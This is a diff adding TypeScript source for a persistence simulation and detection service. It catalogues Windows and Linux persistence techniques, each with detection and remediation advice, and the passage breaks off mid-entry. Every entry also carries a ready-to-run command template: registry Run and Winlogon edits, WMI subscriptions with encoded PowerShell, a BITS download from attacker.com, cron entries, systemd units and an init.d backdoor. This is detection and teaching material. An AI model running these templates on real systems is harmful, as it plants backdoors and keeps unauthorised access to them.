@@ -1,0 +1,2002 @@
+     1→/**
+     2→ * SECURITI Persistence Toolkit
+     3→ * Post-Exploitation Persistence Simulation Service
+     4→ * Port: 3114
+     5→ * 
+     6→ * This service simulates and detects persistence mechanisms used by attackers
+     7→ * to maintain access after initial compromise.
+     8→ */
+     9→
+    10→// ============================================================================
+    11→// Types and Interfaces
+    12→// ============================================================================
+    13→
+    14→interface PersistenceTechnique {
+    15→  id: string;
+    16→  name: string;
+    17→  platform: 'windows' | 'linux' | 'macos' | 'all';
+    18→  category: 'registry' | 'scheduled' | 'service' | 'file' | 'network' | 'other';
+    19→  difficulty: 'easy' | 'medium' | 'hard' | 'expert';
+    20→  detectionDifficulty: 'easy' | 'medium' | 'hard';
+    21→  stealthLevel: number; // 1-10
+    22→  persistenceLevel: 'user' | 'admin' | 'system' | 'kernel';
+    23→  description: string;
+    24→  commandTemplate: string;
+    25→  detectionMethod: string;
+    26→  remediation: string;
+    27→  indicators: string[];
+    28→  riskScore: number; // 1-100
+    29→}
+    30→
+    31→interface SimulationRequest {
+    32→  techniqueId: string;
+    33→  targetPath?: string;
+    34→  payload?: string;
+    35→  options?: Record<string, unknown>;
+    36→}
+    37→
+    38→interface DetectionRequest {
+    39→  scanType?: 'quick' | 'full' | 'custom';
+    40→  targets?: string[];
+    41→  includeNetwork?: boolean;
+    42→}
+    43→
+    44→interface AuditRequest {
+    45→  scope?: 'user' | 'system' | 'full';
+    46→  severityFilter?: ('low' | 'medium' | 'high' | 'critical')[];
+    47→  includeRemediation?: boolean;
+    48→}
+    49→
+    50→interface ReportRequest {
+    51→  techniques: string[];
+    52→  format?: 'json' | 'summary' | 'detailed';
+    53→  includeIndicators?: boolean;
+    54→  includeRemediation?: boolean;
+    55→}
+    56→
+    57→interface ApiResponse<T> {
+    58→  success: boolean;
+    59→  data: T;
+    60→  timestamp: string;
+    61→  error?: string;
+    62→}
+    63→
+    64→// ============================================================================
+    65→// Persistence Techniques Database (40+ Techniques)
+    66→// ============================================================================
+    67→
+    68→const persistenceTechniques: PersistenceTechnique[] = [
+    69→  // ==========================================================================
+    70→  // WINDOWS PERSISTENCE TECHNIQUES
+    71→  // ==========================================================================
+    72→  
+    73→  // Registry-based
+    74→  {
+    75→    id: "win-reg-run-keys",
+    76→    name: "Registry Run Keys",
+    77→    platform: "windows",
+    78→    category: "registry",
+    79→    difficulty: "easy",
+    80→    detectionDifficulty: "easy",
+    81→    stealthLevel: 2,
+    82→    persistenceLevel: "user",
+    83→    description: "Modifies Run or RunOnce registry keys in HKCU or HKLM to execute payload at user logon.",
+    84→    commandTemplate: `reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v "UpdateService" /t REG_SZ /d "C:\\Users\\Public\\update.exe" /f`,
+    85→    detectionMethod: "Monitor registry changes to Run/RunOnce keys using Sysmon Event ID 12-14 or Windows Event Forwarding.",
+    86→    remediation: "Delete the malicious registry value: reg delete 'HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' /v 'UpdateService' /f",
+    87→    indicators: [
+    88→      "New entries in HKCU/HKLM Run keys",
+    89→      "Unusual executable paths in Run values",
+    90→      "Recently modified Run key timestamps",
+    91→      "Payload files in user-writable directories"
+    92→    ],
+    93→    riskScore: 65
+    94→  },
+    95→  {
+    96→    id: "win-reg-runonce",
+    97→    name: "Registry RunOnce Keys",
+    98→    platform: "windows",
+    99→    category: "registry",
+   100→    difficulty: "easy",
+   101→    detectionDifficulty: "easy",
+   102→    stealthLevel: 3,
+   103→    persistenceLevel: "user",
+   104→    description: "Uses RunOnce registry keys that auto-delete after execution, making detection harder after the fact.",
+   105→    commandTemplate: `reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce" /v "SetupComplete" /t REG_SZ /d "C:\\Temp\\setup.exe" /f`,
+   106→    detectionMethod: "Real-time monitoring of RunOnce keys before deletion. Use ETW tracing for registry operations.",
+   107→    remediation: "Monitor and block RunOnce modifications. Delete suspicious entries immediately upon discovery.",
+   108→    indicators: [
+   109→      "Temporary entries in RunOnce keys",
+   110→      "Executables in temp directories referenced by RunOnce",
+   111→      "Single-execution patterns in registry"
+   112→    ],
+   113→    riskScore: 60
+   114→  },
+   115→  {
+   116→    id: "win-reg-userinit",
+   117→    name: "UserInit DLL",
+   118→    platform: "windows",
+   119→    category: "registry",
+   120→    difficulty: "medium",
+   121→    detectionDifficulty: "medium",
+   122→    stealthLevel: 5,
+   123→    persistenceLevel: "system",
+   124→    description: "Appends malicious DLL to UserInit registry value, loading it during user initialization before explorer.exe.",
+   125→    commandTemplate: `reg add "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon" /v UserInit /t REG_SZ /d "C:\\Windows\\system32\\userinit.exe,C:\\Windows\\malicious.dll" /f`,
+   126→    detectionMethod: "Baseline UserInit value (should only be userinit.exe). Monitor Winlogon key changes via Sysmon.",
+   127→    remediation: "Reset UserInit to default: C:\\Windows\\system32\\userinit.exe. Remove appended DLL path.",
+   128→    indicators: [
+   129→      "UserInit value contains comma or multiple paths",
+   130→      "Unknown DLLs appended to UserInit",
+   131→      "Winlogon key modification events"
+   132→    ],
+   133→    riskScore: 78
+   134→  },
+   135→  {
+   136→    id: "win-reg-shell-spawn",
+   137→    name: "Shell Spawn/Legacy Spawning",
+   138→    platform: "windows",
+   139→    category: "registry",
+   140→    difficulty: "medium",
+   141→    detectionDifficulty: "medium",
+   142→    stealthLevel: 6,
+   143→    persistenceLevel: "system",
+   144→    description: "Modifies Shell registry value to spawn attacker's code instead of or alongside explorer.exe.",
+   145→    commandTemplate: `reg add "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon" /v Shell /t REG_SZ /d "explorer.exe,C:\\Windows\\payload.exe" /f`,
+   146→    detectionMethod: "Monitor Shell registry value. Default should be just 'explorer.exe'. Alert on any deviation.",
+   147→    remediation: "Reset Shell value to 'explorer.exe'. Investigate any appended executables.",
+   148→    indicators: [
+   149→      "Shell value differs from default explorer.exe",
+   150→      "Multiple processes in Shell value",
+   151→      "Winlogon key modifications with admin privileges"
+   152→    ],
+   153→    riskScore: 80
+   154→  },
+   155→  {
+   156→    id: "win-regNotify",
+   157→    name: "Registry Notify Changes",
+   158→    platform: "windows",
+   159→    category: "registry",
+   160→    difficulty: "hard",
+   161→    detectionDifficulty: "hard",
+   162→    stealthLevel: 7,
+   163→    persistenceLevel: "system",
+   164→    description: "Uses AppInit_DLLs or Notify routines to load DLLs into processes loading user32.dll.",
+   165→    commandTemplate: `reg add "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows" /v AppInit_DLLs /t REG_SZ /d "C:\\Windows\\System32\\evil.dll" /f\nreg add "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows" /v LoadAppInit_DLLs /t REG_DWORD /d 1 /f`,
+   166→    detectionMethod: "Monitor AppInit_DLLs value and LoadAppInit_DLLs setting. Use DLL load monitoring.",
+   167→    remediation: "Clear AppInit_DLLs value. Set LoadAppInit_DLLs to 0. Remove referenced DLLs.",
+   168→    indicators: [
+   169→      "Non-empty AppInit_DLLs value",
+   170→      "LoadAppInit_DLLs set to 1",
+   171→      "Unknown DLLs in system32 referenced",
+   172→      "DLL loaded into multiple processes"
+   173→    ],
+   174→    riskScore: 75
+   175→  },
+   176→
+   177→  // Scheduled Tasks
+   178→  {
+   179→    id: "win-sched-task",
+   180→    name: "Scheduled Tasks",
+   181→    platform: "windows",
+   182→    category: "scheduled",
+   183→    difficulty: "easy",
+   184→    detectionDifficulty: "easy",
+   185→    stealthLevel: 3,
+   186→    persistenceLevel: "admin",
+   187→    description: "Creates or modifies scheduled tasks to execute payloads on triggers like logon, startup, or idle.",
+   188→    commandTemplate: `schtasks /create /tn "Java Update" /tr "C:\\ProgramData\\javaupd.exe" /sc onlogon /ru SYSTEM /rl HIGHEST /f`,
+   189→    detectionMethod: "Audit task creation/modification events (Event ID 4698). Monitor Task Scheduler for new tasks.",
+   190→    remediation: "Delete malicious task: schtasks /delete /tn 'Java Update' /f. Remove payload file.",
+   191→    indicators: [
+   192→      "New scheduled tasks with unusual names",
+   193→      "Tasks running from non-standard locations",
+   194→      "Tasks configured as SYSTEM with highest privileges",
+   195→      "Tasks triggering on logon/startup/idle"
+   196→    ],
+   197→    riskScore: 70
+   198→  },
+   199→  {
+   200→    id: "win-sched-task-com",
+   201→    name: "Scheduled Task COM Handler",
+   202→    platform: "windows",
+   203→    category: "scheduled",
+   204→    difficulty: "hard",
+   205→    detectionDifficulty: "hard",
+   206→    stealthLevel: 8,
+   207→    persistenceLevel: "admin",
+   208→    description: "Uses COM object handlers in scheduled tasks to proxy execution through legitimate-looking objects.",
+   209→    commandTemplate: `schtasks /create /tn "Windows Security" /xml sec_task.xml /f\n<!-- XML contains Actions -> ComHandler -> CLSID reference -->`,
+   210→    detectionMethod: "Parse task XML for ComHandler actions. Cross-reference CLSIDs with known good values.",
+   211→    remediation: "Delete tasks with COM handlers. Remove registered malicious COM objects.",
+   212→    indicators: [
+   213→      "Tasks using ComHandler action type",
+   214→      "Unregistered or unknown CLSID references",
+   215→      "Task XML with embedded COM objects",
+   216→      "CLSID pointing to unusual DLLs"
+   217→    ],
+   218→    riskScore: 82
+   219→  },
+   220→
+   221→  // Services
+   222→  {
+   223→    id: "win-service-create",
+   224→    name: "Service Creation",
+   225→    platform: "windows",
+   226→    category: "service",
+   227→    difficulty: "medium",
+   228→    detectionDifficulty: "easy",
+   229→    stealthLevel: 4,
+   230→    persistenceLevel: "system",
+   231→    description: "Creates a new Windows service that starts automatically and runs attacker's payload.",
+   232→    commandTemplate: `sc create "Windows Defender Service" binPath= "C:\\Program Files\\Windows Defender\\svc.exe" start= auto DisplayName= "Windows Defender Service"\nsc description "Windows Defender Service" "Provides real-time protection"\nsc start "Windows Defender Service"`,
+   233→    detectionMethod: "Monitor service creation events (Event ID 4697). Audit new services regularly.",
+   234→    remediation: "Stop and delete service: sc stop 'ServiceName' && sc delete 'ServiceName'. Remove binary.",
+   235→    indicators: [
+   236→      "New services with auto-start",
+   237→      "Services pointing to user-writable directories",
+   238→      "Services mimicking legitimate names",
+   239→      "Service creation by non-admin accounts"
+   240→    ],
+   241→    riskScore: 77
+   242→  },
+   243→  {
+   244→    id: "win-service-modify",
+   245→    name: "Service Modification",
+   246→    platform: "windows",
+   247→    category: "service",
+   248→    difficulty: "medium",
+   249→    detectionDifficulty: "medium",
+   250→    stealthLevel: 5,
+   251→    persistenceLevel: "system",
+   252→    description: "Modifies existing service ImagePath to execute attacker's code while maintaining service appearance.",
+   253→    commandTemplate: `sc config "wuauserv" binPath= "C:\\Windows\\System32\\wuauserv.exe & C:\\Payload\\evil.exe"\nsc failurecommand "wuauserv" command= "C:\\Payload\\evil.exe" actions= restart/60000/restart/60000//60000`,
+   254→    detectionMethod: "Baseline service configurations. Monitor ImagePath changes. Detect command chaining.",
+   255→    remediation: "Restore original service configuration. Check all modified services against known-good baseline.",
+   256→    indicators: [
+   257→      "ImagePath changes for existing services",
+   258→      "Command chaining in service binaries",
+   259→      "Failure commands pointing to unusual paths",
+   260→      "Service configuration drift from baseline"
+   261→    ],
+   262→    riskScore: 79
+   263→  },
+   264→
+   265→  // WMI
+   266→  {
+   267→    id: "win-wmi-event",
+   268→    name: "WMI Event Subscription",
+   269→    platform: "windows",
+   270→    category: "other",
+   271→    difficulty: "hard",
+   272→    detectionDifficulty: "hard",
+   273→    stealthLevel: 8,
+   274→    persistenceLevel: "admin",
+   275→    description: "Creates permanent WMI event filters, consumers, and bindings that trigger on system events.",
+   276→    commandTemplate: `# PowerShell WMI Persistence\n$Filter = Set-WmiInstance -Namespace root\\subscription -Class __EventFilter -Property @{Name="StartupFilter"; Query="SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerFormattedRawCounter'"; QueryLanguage="WQL"}\n$Consumer = Set-WmiInstance -Namespace root\\subscription -Class CommandLineEventConsumer -Property @{Name="StartupConsumer"; CommandLineTemplate="powershell -enc <base64>"; ExecutablePath="powershell.exe"}\nSet-WmiInstance -Namespace root\\subscription -Class __FilterToConsumerBinding -Property @{Filter=$Filter; Consumer=$Consumer}`,
+   277→    detectionMethod: "Enumerate WMI subscriptions: Get-WmiObject -Namespace root\\subscription -Class __FilterToConsumerBinding. Monitor for new subscriptions.",
+   278→    remediation: "Remove WMI event filter, consumer, and binding objects from root\\subscription namespace.",
+   279→    indicators: [
+   280→      "Active WMI event subscriptions in root\\subscription",
+   281→      "Event consumers with encoded commands",
+   282→      "Filters watching for process start/logon events",
+   283→      "Persistent WMI bindings surviving reboots"
+   284→    ],
+   285→    riskScore: 88
+   286→  },
+   287→  {
+   288→    id: "win-wmi-provider",
+   289→    name: "WMI Provider Registration",
+   290→    platform: "windows",
+   291→    category: "other",
+   292→    difficulty: "expert",
+   293→    detectionDifficulty: "expert",
+   294→    stealthLevel: 9,
+   295→    persistenceLevel: "system",
+   296→    description: "Registers a malicious WMI provider DLL that gets loaded whenever WMI queries specific classes.",
+   297→    commandTemplate: `# Register malicious WMI provider\nmofcomp -N:\\root\\security malicious_provider.mof\n# MOF file registers provider DLL that loads on class access`,
+   298→    detectionMethod: "Audit WMI providers for unknown/unregistered DLLs. Monitor MOF compilation events.",
+   299→    remediation: "Unregister malicious WMI provider. Remove provider DLL. Clear related WMI classes.",
+   300→    indicators: [
+   301→      "Unknown WMI providers in repository",
+   302→      "Provider DLLs in non-standard locations",
+   303→      "Recent MOF compilations",
+   304→      "Providers loaded into wmiprvse.exe"
+   305→    ],
+   306→    riskScore: 92
+   307→  },
+   308→
+   309→  // DLL Hijacking
+   310→  {
+   311→    id: "win-dll-hijack",
+   312→    name: "DLL Search Order Hijacking",
+   313→    platform: "windows",
+   314→    category: "file",
+   315→    difficulty: "medium",
+   316→    detectionDifficulty: "medium",
+   317→    stealthLevel: 6,
+   318→    persistenceLevel: "user",
+   319→    description: "Places malicious DLL in application directory to be loaded instead of legitimate DLL due to search order.",
+   320→    commandTemplate: `# Identify vulnerable applications with missing DLLs\ncopy evil.dll "C:\\Program Files\\App\\version.dll"\n# When app launches, loads attacker's version.dll instead of system version.dll`,
+   321→    detectionMethod: "Monitor DLL loads with Sysmon Event ID 7. Use KnownDlls analysis. Check for unsigned DLLs.",
+   322→    remediation: "Remove malicious DLL. Apply updates fixing DLL search order. Enable Safe DLL Search Mode.",
+   323→    indicators: [
+   324→      "Unsigned DLLs in application directories",
+   325→      "DLLs with recent timestamps in old installations",
+   326→      "DLLs loaded from executable directory vs System32",
+   327→      "Missing DLL dependencies exploited"
+   328→    ],
+   329→    riskScore: 72
+   330→  },
+   331→  {
+   332→    id: "win-dll-side-load",
+   333→    name: "DLL Side-Loading",
+   334→    platform: "windows",
+   335→    category: "file",
+   336→    difficulty: "medium",
+   337→    detectionDifficulty: "hard",
+   338→    stealthLevel: 7,
+   339→    persistenceLevel: "user",
+   340→    description: "Abuses legitimate signed applications that side-load DLLs, providing code signing bypass.",
+   341→    commandTemplate: `# Find signed binaries that side-load DLLs\ncopy evil.dll "C:\\Program Files\\SignedApp\\extensions\\ext.dll"\n# Launch signed app which loads our DLL with its signature`,
+   342→    detectionMethod: "Identify applications known to side-load DLLs. Monitor child process creation from signed binaries.",
+   343→    remediation: "Block known side-loading vectors. Replace vulnerable applications. Monitor for side-loaded DLLs.",
+   344→    indicators: [
+   345→      "Known side-loading executables running",
+   346→      "Unexpected child processes from signed apps",
+   347→      "DLLs loaded by Microsoft-signed binaries from unusual paths",
+   348→      "Process tree anomalies"
+   349→    ],
+   350→    riskScore: 76
+   351→  },
+   352→
+   353→  // COM Hijacking
+   354→  {
+   355→    id: "win-com-hijack",
+   356→    name: "COM Object Hijacking",
+   357→    platform: "windows",
+   358→    category: "other",
+   359→    difficulty: "hard",
+   360→    detectionDifficulty: "hard",
+   361→    stealthLevel: 7,
+   362→    persistenceLevel: "user",
+   363→    description: "Modifies COM object InProcServer32 to point to malicious DLL, executed when COM object is instantiated.",
+   364→    commandTemplate: `reg add "HKCU\\Software\\Classes\\CLSID\\{Malicious GUID}\\InProcServer32" /ve /d "C:\\Users\\victim\\AppData\\Local\\com.dll" /f\nreg add "HKCU\\Software\\Classes\\CLSID\\{Malicious GUID}\\InProcServer32" /v ThreadingModel /d Apartment /f`,
+   365→    detectionMethod: "Monitor CLSID registrations. Compare COM objects against known-good baseline. Track InProcServer32 changes.",
+   366→    remediation: "Delete hijacked CLSID keys. Restore original InProcServer32 values if modified.",
+   367→    indicators: [
+   368→      "New CLSID registrations under current user",
+   369→      "InProcServer32 pointing to user directories",
+   370→      "COM objects with unusual threading models",
+   371→      "CLSID GUIDs not in Microsoft's database"
+   372→    ],
+   373→    riskScore: 81
+   374→  },
+   375→
+   376→  // BITS Jobs
+   377→  {
+   378→    id: "win-bits-jobs",
+   379→    name: "BITS Jobs",
+   380→    platform: "windows",
+   381→    category: "other",
+   382→    difficulty: "medium",
+   383→    detectionDifficulty: "medium",
+   384→    stealthLevel: 5,
+   385→    persistenceLevel: "user",
+   386→    description: "Creates Background Intelligent Transfer Service jobs that download and execute payloads.",
+   387→    commandTemplate: `Import-Module BitsTransfer\nStart-BitsTransfer -Source "http://attacker.com/payload.exe" -Destination "C:\\ProgramData\\update.exe" -Priority Foreground\nStart-BitsTransfer -Source "http://attacker.com/payload2.exe" -Destination "C:\\ProgramData\\update2.exe" -Suspend\n# Job persists until completed`,
+   388→    detectionMethod: "Enumerate BITS jobs: bitsadmin /list /verbose. Monitor BITS job creation events.",
+   389→    remediation: "Remove BITS jobs: bitsadmin /job {guid} /complete or /cancel. Delete downloaded files.",
+   390→    indicators: [
+   391→      "BITS jobs with unusual URLs",
+   392→      "Jobs downloading executables",
+   393→      "Suspended BITS jobs persisting across reboots",
+   394→      "Downloads to unusual destinations"
+   395→    ],
+   396→    riskScore: 68
+   397→  },
+   398→
+   399→  // Screensaver
+   400→  {
+   401→    id: "win-screensaver",
+   402→    name: "Screensaver Replacement",
+   403→    platform: "windows",
+   404→    category: "file",
+   405→    difficulty: "easy",
+   406→    detectionDifficulty: "easy",
+   407→    stealthLevel: 3,
+   408→    persistenceLevel: "user",
+   409→    description: "Replaces screensaver with malicious executable or modifies screensaver registry settings.",
+   410→    commandTemplate: `copy /y payload.scr "C:\\Windows\\System32\\photos.scr"\nreg add "HKCU\\Control Panel\\Desktop" /v SCRNSAVE.EXE /t REG_SZ /d "C:\\Windows\\System32\\photos.scr" /f\nreg add "HKCU\\Control Panel\\Desktop" /v ScreenSaveTimeOut /t REG_SZ /d 60 /f`,
+   411→    detectionMethod: "Monitor .scr files and Screensaver registry value. Hash verify system screensavers.",
+   412→    remediation: "Restore original screensaver. Reset SCRNSAVE.EXE registry value. Verify .scr file integrity.",
+   413→    indicators: [
+   414→      "Screensaver registry value changed",
+   415→      "Modified .scr files in System32",
+   416→      "Screensaver timeout set to low value",
+   417→      "Unsigned screensaver executables"
+   418→    ],
+   419→    riskScore: 55
+   420→  },
+   421→
+   422→  // Shortcut Modification
+   423→  {
+   424→    id: "win-shortcut-mod",
+   425→    name: "Shortcut Modification (.LNK)",
+   426→    platform: "windows",
+   427→    category: "file",
+   428→    difficulty: "easy",
+   429→    detectionDifficulty: "medium",
+   430→    stealthLevel: 4,
+   431→    persistenceLevel: "user",
+   432→    description: "Modifies .lnk shortcut files to include additional malicious commands or change target.",
+   433→    commandTemplate: `# Modify Startup folder shortcut\n$psh = New-Object -ComObject WScript.Shell\n$sc = $psh.CreateShortcut("$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\Notepad.lnk")\n$sc.TargetPath = "C:\\Windows\\System32\\cmd.exe"\n$sc.Arguments = "/c notepad.exe & C:\\Payload\\hidden.exe"\n$sc.Save()`,
+   434→    detectionMethod: "Monitor LNK file modifications. Parse shortcut targets for command chaining. Watch Startup folder.",
+   435→    remediation: "Restore original shortcuts. Remove malicious arguments. Monitor for shortcut changes.",
+   436→    indicators: [
+   437→      "Modified shortcuts in Startup folders",
+   438→      "Shortcuts with unusual arguments",
+   439→      "Recent LNK file modifications",
+   440→      "Shortcuts pointing to cmd/powershell with arguments"
+   441→    ],
+   442→    riskScore: 58
+   443→  },
+   444→
+   445→  // NetSh Helper
+   446→  {
+   447→    id: "win-netsh-helper",
+   448→    name: "NetSH Helper DLL",
+   449→    platform: "windows",
+   450→    category: "other",
+   451→    difficulty: "hard",
+   452→    detectionDifficulty: "hard",
+   453→    stealthLevel: 7,
+   454→    persistenceLevel: "admin",
+   455→    description: "Registers malicious NetSH helper DLL that gets loaded when netsh is used (commonly by other software).",
+   456→    commandTemplate: `reg add "HKLM\\SOFTWARE\\Microsoft\\NetSh" /v EvilHelper /t REG_SZ /d "C:\\Windows\\System32\\evilhelper.dll" /f\n# DLL loaded automatically when netsh executes any command`,
+   457→    detectionMethod: "Audit NetSH helper registrations. Monitor helper DLL loads. Baseline known helpers.",
+   458→    remediation: "Remove NetSH helper registration. Delete helper DLL. Restart affected services.",
+   459→    indicators: [
+   460→      "Unknown NetSH helpers registered",
+   461→      "Helper DLLs in unusual locations",
+   462→      "netsh process loading unexpected DLLs",
+   463→      "NetSh registry key modifications"
+   464→    ],
+   465→    riskScore: 83
+   466→  },
+   467→
+   468→  // Office Add-ins
+   469→  {
+   470→    id: "win-office-addin",
+   471→    name: "Office Application Add-in",
+   472→    platform: "windows",
+   473→    category: "other",
+   474→    difficulty: "medium",
+   475→    detectionDifficulty: "medium",
+   476→    stealthLevel: 5,
+   477→    persistenceLevel: "user",
+   478→    description: "Installs malicious Office add-in (VBA, VSTO, COM) that loads with Office applications.",
+   479→    commandTemplate: `# Register Office add-in\nreg add "HKCU\\Software\\Microsoft\\Office\\Word\\Addins\\EvilAddin" /v Manifest /t REG_SZ /d "C:\\Evil\\manifest.xml" /f\nreg add "HKCU\\Software\\Microsoft\\Office\\Excel\\Addins\\EvilAddin" /v LoadBehavior /t REG_DWORD /d 3 /f`,
+   480→    detectionMethod: "Monitor Office add-in installations. Audit add-in registries. Check Office trust settings.",
+   481→    remediation: "Disable/remove malicious add-in. Clean add-in registry keys. Reset Office security settings.",
+   482→    indicators: [
+   483→      "Unknown Office add-ins registered",
+   484→      "Add-ins loading from user directories",
+   485→      "LoadBehavior set to auto-load",
+   486→      "Add-in manifests on remote servers"
+   487→    ],
+   488→    riskScore: 69
+   489→  },
+   490→
+   491→  // ==========================================================================
+   492→  // LINUX PERSISTENCE TECHNIQUES
+   493→  // ==========================================================================
+   494→
+   495→  // Crontab
+   496→  {
+   497→    id: "linux-crontab",
+   498→    name: "Crontab Persistence",
+   499→    platform: "linux",
+   500→    category: "scheduled",
+   501→    difficulty: "easy",
+   502→    detectionDifficulty: "easy",
+   503→    stealthLevel: 3,
+   504→    persistenceLevel: "user",
+   505→    description: "Adds malicious cron job to user's crontab for scheduled execution of payload.",
+   506→    commandTemplate: `(crontab -l 2>/dev/null; echo "* * * * * /usr/local/bin/.system-update >> /dev/null 2>&1") | crontab -\n# Or directly edit /var/spool/cron/crontabs/<username>`,
+   507→    detectionMethod: "Monitor crontab changes. Audit cron job contents. Alert on new cron entries.",
+   508→    remediation: "Edit crontab: crontab -e and remove malicious entry. Or restore from backup.",
+   509→    indicators: [
+   510→      "Unexpected entries in crontab",
+   511→      "Cron jobs executing hidden files (dotfiles)",
+   512→      "Jobs redirecting output to /dev/null",
+   513→      "Recent crontab modifications"
+   514→    ],
+   515→    riskScore: 65
+   516→  },
+   517→  {
+   518→    id: "linux-cron-d",
+   519→    name: "Cron.d/Cron.daily/hourly",
+   520→    platform: "linux",
+   521→    category: "scheduled",
+   522→    difficulty: "medium",
+   523→    detectionDifficulty: "easy",
+   524→    stealthLevel: 4,
+   525→    persistenceLevel: "admin",
+   526→    description: "Drops script into system cron directories (/etc/cron.d/, /etc/cron.daily/, etc.) for root-level persistence.",
+   527→    commandTemplate: `echo '* * * * * root /usr/local/.cache/systemd > /dev/null 2>&1' > /etc/cron.d/system-update\nchmod 644 /etc/cron.d/system-update`,
+   528→    detectionMethod: "Monitor /etc/cron* directories for new files. Audit file permissions and ownership.",
+   529→    remediation: "Remove malicious file from cron directory. Check for other backdoors.",
+   530→    indicators: [
+   531→      "New files in /etc/cron.d/",
+   532→      "Scripts in /etc/cron.daily/hourly/monthly",
+   533→      "Cron files owned by non-root users",
+   534→      "World-writable cron scripts"
+   535→    ],
+   536→    riskScore: 72
+   537→  },
+   538→
+   539→  // Systemd
+   540→  {
+   541→    id: "linux-systemd-service",
+   542→    name: "Systemd Service",
+   543→    platform: "linux",
+   544→    category: "service",
+   545→    difficulty: "medium",
+   546→    detectionDifficulty: "easy",
+   547→    stealthLevel: 4,
+   548→    persistenceLevel: "system",
+   549→    description: "Creates systemd unit file that starts malicious service at boot or on specific triggers.",
+   550→    commandTemplate: `cat > /etc/systemd/system/dbus-daemon.service << 'EOF'\n[Unit]\nDescription=D-Bus Message Daemon\nAfter=local-fs.target\n\n[Service]\nExecStart=/usr/bin/dbus-daemon --system --fork\nExecStartPost=/opt/.cache/daemon.sh\nRestart=always\n\n[Install]\nWantedBy=multi-user.target\nEOF\nsystemctl daemon-reload\nsystemctl enable dbus-daemon.service`,
+   551→    detectionMethod: "Audit systemd units. Monitor for new/modified service files. Check enabled services.",
+   552→    remediation: "Disable and remove service: systemctl disable && rm unit file. Reload daemon.",
+   553→    indicators: [
+   554→      "New systemd unit files",
+   555→      "Services with ExecStartPost hooks",
+   556→      "Units mimicking legitimate services",
+   557→      "Services starting from unusual paths"
+   558→    ],
+   559→    riskScore: 76
+   560→  },
+   561→  {
+   562→    id: "linux-systemd-timer",
+   563→    name: "Systemd Timer",
+   564→    platform: "linux",
+   565→    category: "scheduled",
+   566→    difficulty: "medium",
+   567→    detectionDifficulty: "medium",
+   568→    stealthLevel: 5,
+   569→    persistenceLevel: "system",
+   570→    description: "Creates systemd timer unit for persistent scheduled execution with calendar or monotonic triggers.",
+   571→    commandTemplate: `cat > /etc/systemd/system/update-check.timer << 'EOF'\n[Timer]\nOnBootSec=300\nOnUnitActiveSec=3600\nUnit=update-check.service\n\n[Install]\nWantedBy=timers.target\nEOF\ncat > /etc/systemd/system/update-check.service << 'EOF'\n[Service]\nType=oneshot\nExecStart=/opt/.system/update-check.sh\nEOF\nsystemctl daemon-reload\nsystemctl enable --now update-check.timer`,
+   572→    detectionMethod: "List active timers: systemctl list-timers. Monitor timer unit creations.",
+   573→    remediation: "Disable timer: systemctl disable timer-name. Remove timer and service files.",
+   574→    indicators: [
+   575→      "Active systemd timers with short intervals",
+   576→      "Timers triggering shortly after boot",
+   577→      "Timer/service pairs in unusual locations",
+   578→      "OnBootSec timers for persistence"
+   579→    ],
+   580→    riskScore: 74
+   581→  },
+   582→  {
+   583→    id: "linux-systemd-path",
+   584→    name: "Systemd Path Unit",
+   585→    platform: "linux",
+   586→    category: "service",
+   587→    difficulty: "hard",
+   588→    detectionDifficulty: "hard",
+   589→    stealthLevel: 7,
+   590→    persistenceLevel: "system",
+   591→    description: "Creates path-activated systemd unit that triggers when files are modified in watched paths.",
+   592→    commandTemplate: `cat > /etc/systemd/system/auth-monitor.path << 'EOF'\n[Path]\nPathChanged=/etc/passwd\nPathChanged=/etc/shadow\nUnit=auth-monitor.service\n\n[Install]\nWantedBy=multi-user.target\nEOF\ncat > /etc/systemd/system/auth-monitor.service << 'EOF'\n[Service]\nExecStart=/opt/.monitor/check-auth.sh\nEOF\nsystemctl daemon-reload\nsystemctl enable auth-monitor.path`,
+   593→    detectionMethod: "List path units: systemctl list-units --type=path. Monitor for path watchers on sensitive files.",
+   594→    remediation: "Disable path unit. Remove watcher. Investigate what triggered the unit.",
+   595→    indicators: [
+   596→      "Path units watching sensitive files",
+   597→      "Units monitoring /etc/passwd, /etc/shadow",
+   598→      "Path units with PathChanged triggers",
+   599→      "Services triggered by file modifications"
+   600→    ],
+   601→    riskScore: 80
+   602→  },
+   603→
+   604→  // RC Scripts
+   605→  {
+   606→    id: "linux-rc-scripts",
+   607→    name: "RC Init Scripts",
+   608→    platform: "linux",
+   609→    category: "service",
+   610→    difficulty: "medium",
+   611→    detectionDifficulty: "easy",
+   612→    stealthLevel: 4,
+   613→    persistenceLevel: "system",
+   614→    description: "Creates or modifies init.d script for traditional SysVinit-style persistence.",
+   615→    commandTemplate: `cat > /etc/init.d/sshd-backdoor << 'EOF'\n#!/bin/bash\n### BEGIN INIT INFO\n# Provides:          sshd-backdoor\n# Required-Start:    $remote_fs $syslog\n# Required-Stop:     $remote_fs $syslog\n# Default-Start:     2 3 4 5\n# Default-Stop:      0 1 6\n### END INIT INFO\ncase "$1" in\nstart) /opt/.backdoor/connect.sh ;;\nesac\nEOF\nchmod +x /etc/init.d/sshd-backdoor\nupdate-rc.d sshd-backdoor defaults`,
+   616→    detectionMethod: "Audit /etc/init.d/ for unauthorized scripts. Check runlevel symlinks.",
+   617→    remediation: "Remove init script: update-rc.d -f name remove && rm /etc/init.d/name.",
+   618→    indicators: [
+   619→      "New init.d scripts",
+   620→      "Scripts with suspicious names",
+   621→      "Runlevel symlinks to unknown scripts",
+   622→      "Init scripts calling hidden binaries"
+   623→    ],
+   624→    riskScore: 73
+   625→  },
+   626→
+   627→  // Shell Profiles
+   628→  {
+   629→    id: "linux-bash-profile",
+   630→    name: "Bash Profile/RC Modification",
+   631→    platform: "linux",
+   632→    category: "file",
+   633→    difficulty: "easy",
+   634→    detectionDifficulty: "easy",
+   635→    stealthLevel: 2,
+   636→    persistenceLevel: "user",
+   637→    description: "Appends malicious code to shell profile files (.bashrc, .profile, .zshrc) executed at login.",
